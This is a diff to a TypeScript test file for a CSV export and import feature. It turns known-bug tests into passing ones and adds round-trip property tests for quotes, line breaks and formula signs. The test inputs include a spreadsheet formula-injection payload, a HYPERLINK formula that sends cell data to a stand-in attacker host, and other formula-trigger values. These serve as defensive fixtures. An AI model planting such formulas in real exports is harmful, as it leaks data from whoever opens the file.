@@ -73,8 +73,8 @@ describe("CSV export", () => {
     expect(parseImportFile(Buffer.from(json))).toMatchObject({ format: "json", rows: [{ displayName: "A" }] });
   });
 
-  it.fails.each(['=HYPERLINK("http://evil.example?x="&A1,"Open")', "+1+1", "-2+3", "@SUM(A1)", "\t=1+1"])(
-    "BUG: a customer named %j runs as a formula when staff open the export in Excel",
+  it.each(['=HYPERLINK("http://evil.example?x="&A1,"Open")', "+1+1", "-2+3", "@SUM(A1)", "\t=1+1"])(
+    "a customer named %j is shown as text when staff open the export in Excel",
     (displayName) => {
       const cell = dataLines(toCSV([{ displayName }], ["displayName"]));
       expect(cell.replace(/^"/, "")).not.toMatch(/^[=+\-@\t]/);
@@ -104,6 +104,17 @@ describe("export then import", () => {
     expect(validateVendorRow(row, 0)).toEqual({ ok: true, data: expect.objectContaining(vendor) });
   });
 
+  it.each(["+44 20 7946 0958", "-12.50", "'=1+1", "''+x", "'tis", "@shop", "=A1\n+B1"])(
+    "gives back %j however often it goes round",
+    (notes) => {
+      let value: unknown = notes;
+      for (let round = 0; round < 3; round += 1) {
+        [{ notes: value }] = importBack(vendorsToCSV([toExportVendor({ displayName: "V", notes: value as string })]));
+      }
+      expect(value).toBe(notes);
+    },
+  );
+
   it("keeps any single-line text intact", async () => {
     // Outer spaces are trimmed on purpose, and a row of only blanks is skipped.
     const text = fc
@@ -117,10 +128,23 @@ describe("export then import", () => {
     );
   });
 
-  it.fails("BUG: a vendor with a multi-line note cannot be imported back from its own export", () => {
+  it("a vendor with a multi-line note can be imported back from its own export", () => {
     const rows = importBack(vendorsToCSV([toExportVendor({ ...vendor, notes: "line one\nline two" })]));
     expect(rows).toHaveLength(1);
     expect(validateCustomerRow(rows[0], 0)).toMatchObject({ ok: true });
     expect(rows[0].notes).toBe("line one\nline two");
+  });
+
+  it("keeps text with line breaks, quotes, commas and formula signs intact", async () => {
+    const text = fc
+      .array(fc.constantFrom("a", '"', ",", "\n", "\r\n", "'", "=", "+", "-", "@", " "), { minLength: 1 })
+      .map((parts) => parts.join(""))
+      .filter((s) => s.trim() === s);
+    await fc.assert(
+      fc.property(text, text, (displayName, notes) => {
+        const rows = importBack(vendorsToCSV([toExportVendor({ displayName, notes }), toExportVendor({ displayName: "next" })]));
+        expect(rows).toMatchObject([{ displayName, notes }, { displayName: "next" }]);
+      }),
+    );
   });
 });
